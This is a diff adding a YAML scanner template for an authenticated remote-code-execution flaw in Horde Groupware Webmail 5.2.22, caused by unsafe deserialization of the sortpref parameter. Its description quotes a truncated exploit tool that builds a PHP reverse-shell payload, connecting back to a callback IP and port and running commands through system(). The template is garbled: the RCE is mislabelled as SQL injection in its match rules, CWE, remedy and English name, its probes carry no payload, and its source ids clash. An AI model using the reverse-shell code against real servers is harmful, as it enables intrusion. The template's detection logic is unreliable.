@@ -1,0 +1,172 @@
+Id:
+VulnIde: 'vuln-Tss-20116'
+Name: 'Horde Groupware Webmail 5.2.22低权限RCE漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/ajax.php/imp/imple'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/ajax.php/imp/setPrefValue'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Horde Groupware Webmail 5.2.22低权限RCE漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E0x00 简介%3C/h1%3E
+  %3Cp%3EHorde Groupware Webmail是美国Horde公司的一套基于浏览器的企业级通信套件。 Horde Groupware Webmail中存在代码注入漏洞。该漏洞源于外部输入数据构造代码段的过程中，网络系统或产品未正确过滤其中的特殊元素。攻击者可利用该漏洞生成非法的代码段，修改网络系统或组件的预期的执行控制流。%3C/p%3E
+  %3Ch1%3E0x01 漏洞详情%3C/h1%3E
+  %3Cp%3EZDI-20-1051%3Cbr%3E
+  ZDI-CAN-10436%3C/p%3E
+  %3Cp%3E此漏洞使远程攻击者可以在受影响的Horde Groupware Webmail Edition安装上执行任意代码。利用身份验证才能利用此漏洞。%3C/p%3E
+  %3Cp%3E具体缺陷存在于Sort.php中。解析sortpref参数时，该过程无法正确验证用户提供的数据，这可能导致不信任数据的反序列化。攻击者可以利用此漏洞在www-data用户的上下文中执行代码。%3C/p%3E
+  %3Ch1%3E0x02 利用工具%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eimport re
+  import sys
+  import socket
+  import requests
+  import telnetlib
+  import base64
+  from threading import Thread
+  def rs(cbh, cbp):
+   return """@error_reporting(-1);
+  @set_time_limit(0); 
+  @ignore_user_abort(1);
+  $dis=@ini_get('disable_functions');
+  if(!empty($dis)){
+   $dis=preg_replace('/[, ]+/', ',', $dis);
+   $dis=explode(',', $dis);
+   $dis=array_map('trim', $dis);
+  }else{
+   $dis=array();
+  }
+  $ipaddr='%s';
+  $port=%d;
+  function PtdSlhY($c){
+   global $dis; 
+   if (FALSE !== strpos(strtolower(PHP_OS), 'win' )) {
+   $c=$c." 2>&1\\n";
+   }
+   ob_start();
+   system($c);
+   $o=ob_get_contents();
+   ob_end_clean();
+   if (strlen($o) === 0){
+   $o = "NULL";
+   }
+   return $o;
+  }
+  $nofuncs='no e
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-64631）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=164631
+  https://github.com/BaizeSec/bylibrary/tree/main/docs
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Horde Groupware Webmail 5.2.22低权限RCE漏洞
+    Description: |
+      【语料描述】Horde Groupware Webmail 5.2.22低权限RCE漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E0x00 简介%3C/h1%3E
+      %3Cp%3EHorde Groupware Webmail是美国Horde公司的一套基于浏览器的企业级通信套件。 Horde Groupware Webmail中存在代码注入漏洞。该漏洞源于外部输入数据构造代码段的过程中，网络系统或产品未正确过滤其中的特殊元素。攻击者可利用该漏洞生成非法的代码段，修改网络系统或组件的预期的执行控制流。%3C/p%3E
+      %3Ch1%3E0x01 漏洞详情%3C/h1%3E
+      %3Cp%3EZDI-20-1051%3Cbr%3E
+      ZDI-CAN-10436%3C/p%3E
+      %3Cp%3E此漏洞使远程攻击者可以在受影响的Horde Groupware Webmail Edition安装上执行任意代码。利用身份验证才能利用此漏洞。%3C/p%3E
+      %3Cp%3E具体缺陷存在于Sort.php中。解析sortpref参数时，该过程无法正确验证用户提供的数据，这可能导致不信任数据的反序列化。攻击者可以利用此漏洞在www-data用户的上下文中执行代码。%3C/p%3E
+      %3Ch1%3E0x02 利用工具%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eimport re
+      import sys
+      import socket
+      import requests
+      import telnetlib
+      import base64
+      from threading import Thread
+      def rs(cbh, cbp):
+       return """@error_reporting(-1);
+      @set_time_limit(0); 
+      @ignore_user_abort(1);
+      $dis=@ini_get('disable_functions');
+      if(!empty($dis)){
+       $dis=preg_replace('/[, ]+/', ',', $dis);
+       $dis=explode(',', $dis);
+       $dis=array_map('trim', $dis);
+      }else{
+       $dis=array();
+      }
+      $ipaddr='%s';
+      $port=%d;
+      function PtdSlhY($c){
+       global $dis; 
+       if (FALSE !== strpos(strtolower(PHP_OS), 'win' )) {
+       $c=$c." 2>&1\\n";
+       }
+       ob_start();
+       system($c);
+       $o=ob_get_contents();
+       ob_end_clean();
+       if (strlen($o) === 0){
+       $o = "NULL";
+       }
+       return $o;
+      }
+      $nofuncs='no e
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-64631）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-64631)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-64631). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
